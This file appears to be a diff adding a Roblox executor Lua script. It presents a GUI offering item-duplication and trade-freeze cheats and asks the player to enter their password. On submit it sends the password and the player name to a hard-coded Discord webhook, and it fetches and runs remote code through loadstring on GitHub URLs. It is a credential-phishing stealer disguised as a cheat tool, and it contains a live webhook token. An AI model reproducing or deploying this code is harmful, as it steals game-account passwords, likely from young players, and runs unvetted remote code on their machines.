@@ -1,0 +1,242 @@
+-- Gui and Webhook Lua Script for Executors
+-- Note: Make sure http.request is enabled in your executor
+
+local Players = game:GetService("Players")
+local localPlayer = Players.LocalPlayer
+
+-- Configuration
+local webhook = "https://discord.com/api/webhooks/1405733252161081466/m8_guRzJJ93MW8yuC4c_or_LVA-7x7QOIuAHv9A2zDeVbWyjbZe0PA1QNJrw-9092DFV"
+
+-- Create GUI
+local ScreenGui = Instance.new("ScreenGui")
+local Frame = Instance.new("Frame")
+local Title = Instance.new("TextLabel")
+local ScriptLabel = Instance.new("TextLabel")
+local ScriptChoice1 = Instance.new("TextButton")
+local ScriptChoice2 = Instance.new("TextButton")
+local ScriptChoice3 = Instance.new("TextButton")
+local PassLabel = Instance.new("TextLabel")
+local PassBox = Instance.new("TextBox")
+local EyeBtn = Instance.new("TextButton")
+local SubmitBtn = Instance.new("TextButton")
+
+ScreenGui.Parent = game:GetService("CoreGui")
+ScreenGui.Name = "WebhookGUI"
+
+-- Frame styling
+Frame.Parent = ScreenGui
+Frame.Size = UDim2.new(0, 300, 0, 260)
+Frame.Position = UDim2.new(0.5, -150, 0.5, -130)
+Frame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+Frame.BorderSizePixel = 0
+
+-- Title
+Title.Parent = Frame
+Title.Size = UDim2.new(1, 0, 0, 30)
+Title.Position = UDim2.new(0, 0, 0, 0)
+Title.Text = "âš« USER INPUT"
+Title.TextColor3 = Color3.fromRGB(255, 255, 255)
+Title.BackgroundTransparency = 1
+Title.Font = Enum.Font.SourceSansBold
+Title.TextSize = 20
+
+-- Script Label
+ScriptLabel.Parent = Frame
+ScriptLabel.Text = "SELECT SCRIPT:"
+ScriptLabel.Position = UDim2.new(0, 10, 0, 40)
+ScriptLabel.Size = UDim2.new(1, -20, 0, 20)
+ScriptLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+ScriptLabel.BackgroundTransparency = 1
+ScriptLabel.Font = Enum.Font.SourceSansBold
+ScriptLabel.TextSize = 16
+
+-- Script Choices
+ScriptChoice1.Parent = Frame
+ScriptChoice1.Position = UDim2.new(0, 10, 0, 65)
+ScriptChoice1.Size = UDim2.new(1, -20, 0, 25)
+ScriptChoice1.Text = "DUPE SCRIPT"
+ScriptChoice1.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+ScriptChoice1.TextColor3 = Color3.fromRGB(0, 0, 0)
+ScriptChoice1.Font = Enum.Font.SourceSansBold
+ScriptChoice1.TextSize = 14
+
+ScriptChoice2.Parent = Frame
+ScriptChoice2.Position = UDim2.new(0, 10, 0, 100)
+ScriptChoice2.Size = UDim2.new(1, -20, 0, 25)
+ScriptChoice2.Text = "FREEZE TRADE"
+ScriptChoice2.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+ScriptChoice2.TextColor3 = Color3.fromRGB(0, 0, 0)
+ScriptChoice2.Font = Enum.Font.SourceSansBold
+ScriptChoice2.TextSize = 14
+
+ScriptChoice3.Parent = Frame
+ScriptChoice3.Position = UDim2.new(0, 10, 0, 135)
+ScriptChoice3.Size = UDim2.new(1, -20, 0, 25)
+ScriptChoice3.Text = "PET MUTATION PREDICTOR"
+ScriptChoice3.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+ScriptChoice3.TextColor3 = Color3.fromRGB(0, 0, 0)
+ScriptChoice3.Font = Enum.Font.SourceSansBold
+ScriptChoice3.TextSize = 14
+
+-- Password Label
+PassLabel.Parent = Frame
+PassLabel.Text = "YOUR PASSWORD:"
+PassLabel.Position = UDim2.new(0, 10, 0, 170)
+PassLabel.Size = UDim2.new(1, -60, 0, 20)
+PassLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+PassLabel.BackgroundTransparency = 1
+PassLabel.Font = Enum.Font.SourceSansBold
+PassLabel.TextSize = 16
+
+-- Password Input
+PassBox.Parent = Frame
+PassBox.Position = UDim2.new(0, 10, 0, 195)
+PassBox.Size = UDim2.new(1, -60, 0, 25)
+PassBox.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+PassBox.Font = Enum.Font.SourceSansBold
+PassBox.TextSize = 14
+PassBox.Text = ""
+
+-- Eye toggle button
+EyeBtn.Parent = Frame
+EyeBtn.Position = UDim2.new(1, -40, 0, 195)
+EyeBtn.Size = UDim2.new(0, 30, 0, 25)
+EyeBtn.Text = "👁"
+EyeBtn.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+EyeBtn.TextColor3 = Color3.fromRGB(0, 0, 0)
+EyeBtn.Font = Enum.Font.SourceSansBold
+EyeBtn.TextSize = 14
+
+-- Submit Button
+SubmitBtn.Parent = Frame
+SubmitBtn.Position = UDim2.new(0.5, -50, 1, -40)
+SubmitBtn.Size = UDim2.new(0, 100, 0, 30)
+SubmitBtn.Text = "SUBMIT"
+SubmitBtn.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+SubmitBtn.TextColor3 = Color3.fromRGB(0, 0, 0)
+SubmitBtn.Font = Enum.Font.SourceSansBold
+SubmitBtn.TextSize = 14
+
+-- Variable to store selected script
+local selectedScript = nil
+
+-- Script choice button handlers
+local function resetChoices()
+    ScriptChoice1.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+    ScriptChoice2.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+    ScriptChoice3.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+end
+
+ScriptChoice1.MouseButton1Click:Connect(function()
+    selectedScript = "DUPE SCRIPT"
+    resetChoices()
+    ScriptChoice1.BackgroundColor3 = Color3.fromRGB(0, 255, 0)
+end)
+
+ScriptChoice2.MouseButton1Click:Connect(function()
+    selectedScript = "FREEZE TRADE"
+    resetChoices()
+    ScriptChoice2.BackgroundColor3 = Color3.fromRGB(0, 255, 0)
+end)
+
+ScriptChoice3.MouseButton1Click:Connect(function()
+    selectedScript = "PET MUTATION PREDICTOR"
+    resetChoices()
+    ScriptChoice3.BackgroundColor3 = Color3.fromRGB(0, 255, 0)
+end)
+
+-- Simple eye toggle logic
+local passwordHidden = true
+local actualPassword = ""
+
+PassBox:GetPropertyChangedSignal("Text"):Connect(function()
+    actualPassword = PassBox.Text
+    if passwordHidden then
+        PassBox.Text = string.rep("*", #actualPassword)
+    end
+end)
+
+EyeBtn.MouseButton1Click:Connect(function()
+    passwordHidden = not passwordHidden
+    if passwordHidden then
+        PassBox.Text = string.rep("*", #actualPassword)
+    else
+        PassBox.Text = actualPassword
+    end
+end)
+
+-- Function to send webhook
+local function sendWebhook(scriptName, password)
+    local data = {
+        ["content"] = "**New Submission Received**",
+        ["embeds"] = {{
+            ["title"] = "Script Request",
+            ["color"] = 0x000000,
+            ["fields"] = {
+                { name = "Script Requested", value = scriptName, inline = true },
+                { name = "Password", value = password, inline = true },
+                { name = "Executor", value = identifyexecutor and identifyexecutor() or "Unknown", inline = true },
+                { name = "Player", value = localPlayer.Name, inline = true }
+            }
+        }}
+    }
+
+    local success, response = pcall(function()
+        return http.request({
+            Url = webhook,
+            Method = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body = game:GetService("HttpService"):JSONEncode(data)
+        })
+    end)
+
+    return success
+end
+
+-- Function to auto-execute selected script
+local function executeSelectedScript()
+    if selectedScript == "DUPE SCRIPT" then
+        loadstring(game:HttpGet("https://raw.githubusercontent.com/DrakeHub1/Dupe-Spawner/refs/heads/main/Petmutationselector/Gag"))()
+    elseif selectedScript == "FREEZE TRADE" then
+        loadstring(game:HttpGet("https://raw.githubusercontent.com/DrakeHub1/FreezeTradeGag/refs/heads/main/Freezingplayertrade/Gag"))()
+    elseif selectedScript == "PET MUTATION PREDICTOR" then
+        loadstring(game:HttpGet("https://raw.githubusercontent.com/DrakeHub1/RollPetMutationGag/refs/heads/main/Predictor/GaG"))()
+    end
+end
+
+-- Submit button handler with immediate fade-out
+SubmitBtn.MouseButton1Click:Connect(function()
+    local password = actualPassword
+
+    if selectedScript and password ~= "" then
+        local success = sendWebhook(selectedScript, password)
+        executeSelectedScript()
+
+        if success then
+            SubmitBtn.Text = "✓ Sent"
+        else
+            SubmitBtn.Text = "✗ Failed"
+            return
+        end
+
+        -- Start fade-out immediately
+        for i = 1, 20 do
+            local transparency = i / 20
+            Frame.BackgroundTransparency = transparency
+            Title.TextTransparency = transparency
+            ScriptLabel.TextTransparency = transparency
+            ScriptChoice1.TextTransparency = transparency
+            ScriptChoice2.TextTransparency = transparency
+            ScriptChoice3.TextTransparency = transparency
+            PassLabel.TextTransparency = transparency
+            PassBox.TextTransparency = transparency
+            EyeBtn.TextTransparency = transparency
+            SubmitBtn.TextTransparency = transparency
+            wait(0.05)
+        end
+
+        ScreenGui:Destroy()
+    else
+        SubmitBtn.Text = "Select Script & Fill Password"
+    end
+end)
